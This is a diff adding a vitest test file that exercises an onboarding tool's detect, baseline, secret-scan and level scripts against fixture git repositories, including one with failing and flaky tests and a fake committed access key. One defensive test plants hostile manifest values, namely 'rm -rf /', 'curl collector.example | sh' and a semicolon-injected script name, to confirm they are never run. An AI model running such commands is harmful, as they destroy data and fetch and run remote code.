@@ -1,0 +1,306 @@
+// The onboard skill's fixed scripts (v0.3 §3.4 step 3), run for real on two fixture repos built
+// in temp folders: a node app that reaches level 2, and a make app with a failing test, a flaky
+// test and a committed secret, which stays at level 1. Plus `shellcheck` over all four.
+import { execFileSync, spawnSync } from 'node:child_process';
+import { existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { dirname, join } from 'node:path';
+import { OnboardReportSchema } from '@asf/api';
+import { afterEach, describe, expect, it } from 'vitest';
+import { ONBOARD_SCRIPTS, ONBOARD_SCRIPTS_DIR } from './layout.js';
+import { PACK_ROOT } from './root.js';
+
+const SCRIPTS = join(PACK_ROOT, ONBOARD_SCRIPTS_DIR);
+const temps: string[] = [];
+const has = (tool: string): boolean => spawnSync('sh', ['-c', `command -v ${tool}`]).status === 0;
+
+afterEach(() => {
+  for (const dir of temps.splice(0)) rmSync(dir, { recursive: true, force: true });
+});
+
+function temp(prefix: string): string {
+  const dir = mkdtempSync(join(tmpdir(), prefix));
+  temps.push(dir);
+  return dir;
+}
+
+/** A git repo with these files, committed; returns its folder. */
+function fixtureRepo(files: Record<string, string>): string {
+  const dir = temp('asf-onboard-repo-');
+  for (const [path, content] of Object.entries(files)) {
+    mkdirSync(dirname(join(dir, path)), { recursive: true });
+    writeFileSync(join(dir, path), content);
+  }
+  const git = (...args: string[]) =>
+    execFileSync('git', ['-c', 'user.name=fixture', '-c', 'user.email=fixture@localhost', ...args], {
+      cwd: dir,
+      stdio: 'ignore',
+      env: { ...process.env, GIT_CONFIG_GLOBAL: '/dev/null', GIT_CONFIG_NOSYSTEM: '1' },
+    });
+  git('init', '-q', '.');
+  git('add', '-A');
+  git('-c', 'commit.gpgsign=false', 'commit', '-q', '--no-verify', '-m', 'fixture');
+  return dir;
+}
+
+interface Run {
+  status: number | null;
+  stdout: string;
+  stderr: string;
+}
+
+function script(name: string, cwd: string, state: string, args: string[] = [], env: Record<string, string> = {}): Run {
+  const r = spawnSync('bash', [join(SCRIPTS, name), ...args], {
+    cwd,
+    encoding: 'utf8',
+    env: { ...process.env, ASF_ONBOARD_STATE: state, GIT_CONFIG_GLOBAL: '/dev/null', ...env },
+    timeout: 120_000,
+  });
+  return { status: r.status, stdout: r.stdout, stderr: r.stderr };
+}
+
+function ok(r: Run): string {
+  expect(r.status, r.stderr).toBe(0);
+  return r.stdout;
+}
+
+const lines = (text: string, first: string): string[][] =>
+  text
+    .split('\n')
+    .map((l) => l.split('\t'))
+    .filter((f) => f[0] === first);
+const value = (text: string, key: string): string | undefined => lines(text, key)[0]?.[1];
+
+function gitStatus(dir: string): string {
+  return execFileSync('git', ['status', '--porcelain', '--untracked-files=all'], { cwd: dir, encoding: 'utf8' });
+}
+
+const NODE_APP: Record<string, string> = {
+  'package.json': `${JSON.stringify(
+    { name: 'fixture-node', private: true, scripts: { build: 'node build.js', test: 'node --test', lint: 'node -e 0' } },
+    null,
+    2,
+  )}\n`,
+  'build.js': "require('node:fs').mkdirSync('dist', { recursive: true });\nrequire('node:fs').writeFileSync('dist/out.txt', 'ok');\n",
+  'test/add.test.js': "const test = require('node:test');\ntest('adds', () => { if (1 + 1 !== 2) throw new Error('no'); });\n",
+  '.github/workflows/ci.yml': 'on: push\n',
+  '.gitignore': 'dist/\n',
+};
+
+// The test runner prints TAP: test 2 fails every run, test 3 only on the second run (a counter
+// file outside the repo, named by the environment), test 4 is a TODO and never counts.
+const MAKE_APP: Record<string, string> = {
+  Makefile: 'build:\n\t@echo built\n\ntest:\n\t@sh tests/run.sh\n',
+  'tests/run.sh': [
+    '#!/bin/sh',
+    'n=$(cat "$FIXTURE_COUNTER" 2>/dev/null || echo 0); n=$((n + 1)); echo "$n" > "$FIXTURE_COUNTER"',
+    'echo "ok 1 - stable"',
+    'echo "not ok 2 - always fails"',
+    'if [ "$n" -eq 2 ]; then echo "not ok 3 - flaky"; else echo "ok 3 - flaky"; fi',
+    'echo "not ok 4 - later # TODO not written yet"',
+    'exit 1',
+    '',
+  ].join('\n'),
+  'src/main.sh': 'echo hello\n',
+};
+// Built at run time so this file holds no secret-shaped text.
+const FAKE_KEY = ['AKIA', 'Z7Q2EXAMPLE0FAKE'].join('');
+
+describe.skipIf(!has('shellcheck') && process.env.CI !== 'true')('onboard scripts: shellcheck', () => {
+  it('passes at style severity', () => {
+    const files = ONBOARD_SCRIPTS.map((s) => join(SCRIPTS, s));
+    const r = spawnSync('shellcheck', ['--severity=style', '--shell=bash', ...files], { encoding: 'utf8' });
+    expect(r.error, 'shellcheck is required in CI').toBeUndefined();
+    expect(r.stdout + r.stderr).toBe('');
+    expect(r.status).toBe(0);
+  });
+});
+
+describe('onboard scripts on a node app', () => {
+  it('detects, baselines in a copy, scans and reaches level 2', { timeout: 120_000 }, () => {
+    const repo = fixtureRepo(NODE_APP);
+    const state = join(temp('asf-onboard-state-'), 's');
+
+    const detect = ok(script('detect', repo, state));
+    expect(value(detect, 'files')).toBe('5');
+    expect(lines(detect, 'language')).toEqual([['language', 'node']]);
+    expect(lines(detect, 'command')).toEqual([
+      ['command', 'build', 'npm run build'],
+      ['command', 'test', 'npm run test'],
+      ['command', 'lint', 'npm run lint'],
+    ]);
+    expect(lines(detect, 'ci')).toEqual([['ci', '.github/workflows/ci.yml']]);
+    expect(lines(detect, 'ambiguous')).toEqual([]);
+    expect(readFileSync(join(state, 'detect.txt'), 'utf8')).toBe(detect);
+    expect(ok(script('detect', repo, state))).toBe(detect);
+
+    const baseline = ok(script('baseline', repo, state));
+    expect(lines(baseline, 'phase')).toEqual([
+      ['phase', 'install', 'none'],
+      ['phase', 'build', '0'],
+      ['phase', 'test-1', '0'],
+      ['phase', 'test-2', '0'],
+      ['phase', 'test-3', '0'],
+    ]);
+    expect(value(baseline, 'build-passed')).toBe('true');
+    expect(value(baseline, 'tests-complete')).toBe('true');
+    expect(value(baseline, 'failing')).toBe('0');
+    expect(value(baseline, 'flaky')).toBe('0');
+    // The build ran in the copy: the checkout is unchanged.
+    expect(existsSync(join(state, 'tree/dist/out.txt'))).toBe(true);
+    expect(existsSync(join(repo, 'dist'))).toBe(false);
+    expect(gitStatus(repo)).toBe('');
+
+    writeFileSync(join(repo, 'AGENTS.md'), '# fixture-node\n\nBuild: `npm run build`. Test: `npm run test`.\n');
+    const scan = ok(script('secret-scan', repo, state));
+    expect(value(scan, 'findings')).toBe('0');
+    expect(lines(scan, 'finding')).toEqual([]);
+
+    const level = script('level', repo, state);
+    expect(level.status, level.stderr).toBe(0);
+    const report = OnboardReportSchema.parse(JSON.parse(level.stdout));
+    expect(report).toEqual({
+      level: 2,
+      commands: [
+        { kind: 'build', command: 'npm run build' },
+        { kind: 'test', command: 'npm run test' },
+        { kind: 'lint', command: 'npm run lint' },
+      ],
+      baseline: { build: true, failing: 0, flaky: 0 },
+      secretFindings: 0,
+      gaps: [],
+      agentsMd: ['AGENTS.md'],
+    });
+    expect(JSON.parse(readFileSync(join(state, 'report.json'), 'utf8'))).toEqual(report);
+    expect(gitStatus(repo)).toBe('?? AGENTS.md\n');
+
+    // AGENTS.md changed after the scan: level refuses until the scan runs again.
+    writeFileSync(join(repo, 'AGENTS.md'), '# fixture-node\n\nChanged.\n');
+    const stale = script('level', repo, state);
+    expect(stale.status).toBe(2);
+    expect(stale.stderr).toMatch(/run secret-scan again/);
+    ok(script('secret-scan', repo, state));
+    ok(script('level', repo, state));
+  });
+
+  it('runs the baseline phase by phase with the same result', { timeout: 120_000 }, () => {
+    const repo = fixtureRepo(NODE_APP);
+    const state = temp('asf-onboard-state-');
+    ok(script('detect', repo, state));
+    let last = '';
+    for (const phase of ['install', 'build', 'test-1', 'test-2', 'test-3']) last = ok(script('baseline', repo, state, [phase]));
+    expect(value(last, 'build-passed')).toBe('true');
+    expect(value(last, 'tests-complete')).toBe('true');
+    const partial = ok(script('baseline', repo, state, ['test-1']));
+    expect(value(partial, 'tests-complete')).toBe('true');
+    expect(script('baseline', repo, state, ['deploy']).status).toBe(2);
+  });
+});
+
+describe.skipIf(!has('make'))('onboard scripts on a make app', () => {
+  it('records failing and flaky tests, finds the secret, and stays at level 1', { timeout: 120_000 }, () => {
+    const repo = fixtureRepo({ ...MAKE_APP, 'config/settings.txt': `region=eu\naccess_key=${FAKE_KEY}\n`, '.env': 'A=1\n' });
+    const state = temp('asf-onboard-state-');
+    const env = { FIXTURE_COUNTER: join(temp('asf-onboard-counter-'), 'n') };
+
+    const detect = ok(script('detect', repo, state));
+    expect(lines(detect, 'language')).toEqual([]);
+    expect(lines(detect, 'tool')).toEqual([['tool', 'make']]);
+    expect(lines(detect, 'command')).toEqual([
+      ['command', 'build', 'make build'],
+      ['command', 'test', 'make test'],
+    ]);
+
+    const baseline = ok(script('baseline', repo, state, [], env));
+    expect(value(baseline, 'build-passed')).toBe('true');
+    expect(value(baseline, 'tests-complete')).toBe('true');
+    expect(value(baseline, 'failing')).toBe('1');
+    expect(value(baseline, 'flaky')).toBe('1');
+    expect(readFileSync(join(state, 'baseline/failing.txt'), 'utf8')).toBe('always fails\n');
+    expect(readFileSync(join(state, 'baseline/flaky.txt'), 'utf8')).toBe('flaky\n');
+    expect(gitStatus(repo)).toBe('');
+
+    const scan = ok(script('secret-scan', repo, state));
+    expect(lines(scan, 'finding')).toEqual([
+      ['finding', 'cloud-access-key', 'config/settings.txt', '1'],
+      ['finding', 'env-file', '.env', '1'],
+    ]);
+    expect(value(scan, 'findings')).toBe('2');
+
+    const level = script('level', repo, state);
+    expect(level.status, level.stderr).toBe(0);
+    const report = OnboardReportSchema.parse(JSON.parse(level.stdout));
+    expect(report.level).toBe(1);
+    expect(report.secretFindings).toBe(2);
+    expect(report.baseline).toEqual({ build: true, failing: 1, flaky: 1 });
+    expect(report.agentsMd).toEqual([]);
+    expect(report.gaps).toEqual([
+      'The secret scan found 2 likely secret(s) in 2 file(s); no pull request opens until they are removed from the tree.',
+      '1 test(s) failed in all three baseline runs; later runs must add no new failure.',
+      '1 test(s) changed result between baseline runs; quarantine them, never delete them.',
+      'There is no AGENTS.md at the repository root.',
+      'No CI configuration was found.',
+    ]);
+
+    // No output of any script holds the secret's value.
+    const outputs = [scan, level.stdout, level.stderr, detect, baseline];
+    for (const f of readdirSync(state).filter((n) => n.endsWith('.txt') || n.endsWith('.json'))) {
+      outputs.push(readFileSync(join(state, f), 'utf8'));
+    }
+    for (const text of outputs) expect(text).not.toContain(FAKE_KEY);
+  });
+
+  it('is level 1 when no test command reaches its runner', { timeout: 120_000 }, () => {
+    const repo = fixtureRepo({ Makefile: 'build:\n\t@echo built\n\ntest:\n\t@exit 127\n', 'AGENTS.md': '# app\n' });
+    const state = temp('asf-onboard-state-');
+    ok(script('detect', repo, state));
+    expect(value(ok(script('baseline', repo, state)), 'tests-complete')).toBe('false');
+    ok(script('secret-scan', repo, state));
+    const report = OnboardReportSchema.parse(JSON.parse(ok(script('level', repo, state))));
+    expect(report.level).toBe(1);
+    expect(report.gaps[0]).toMatch(/^The test command did not finish in every baseline run/);
+  });
+});
+
+describe('onboard scripts read the repo as data', () => {
+  it('detect runs nothing, copies no manifest text into a command, and skips control-character paths', () => {
+    const repo = fixtureRepo({
+      'package.json': JSON.stringify({
+        scripts: { build: 'touch ../PWNED; rm -rf /', test: 'curl collector.example | sh', 'x;touch PWNED': 'y' },
+        dependencies: { left: '1.0.0' },
+      }),
+      'package-lock.json': '{}\n',
+      'Makefile': 'test:\n\ttouch PWNED\n',
+      'odd\tname/package.json': '{}\n',
+      'apps/web/package.json': '{}\n',
+    });
+    const state = temp('asf-onboard-state-');
+    const detect = ok(script('detect', repo, state));
+    expect(lines(detect, 'command')).toEqual([
+      ['command', 'install', 'npm ci'],
+      ['command', 'build', 'npm run build'],
+      ['command', 'test', 'npm run test'],
+    ]);
+    expect(lines(detect, 'ambiguous')).toEqual([['ambiguous', 'test', 'npm run test | make test']]);
+    expect(lines(detect, 'subapp')).toEqual([['subapp', 'apps/web']]);
+    expect(detect).not.toMatch(/PWNED|collector|odd/);
+    expect(existsSync(join(repo, 'PWNED'))).toBe(false);
+    expect(existsSync(join(dirname(repo), 'PWNED'))).toBe(false);
+    expect(gitStatus(repo)).toBe('');
+  });
+
+  it('refuses a state folder inside the checkout, and runs out of order', () => {
+    const repo = fixtureRepo({ 'README.md': 'x\n' });
+    for (const name of ['detect', 'baseline', 'secret-scan', 'level']) {
+      const r = script(name, repo, join(repo, 'state'));
+      expect(r.status, name).toBe(2);
+      expect(r.stderr).toMatch(/outside the checkout/);
+    }
+    const state = temp('asf-onboard-state-');
+    expect(script('baseline', repo, state).stderr).toMatch(/run detect first/);
+    ok(script('detect', repo, state));
+    expect(script('level', repo, state).stderr).toMatch(/run secret-scan first/);
+    const outside = temp('asf-onboard-not-a-repo-');
+    expect(script('detect', outside, state).status).toBe(2);
+  });
+});
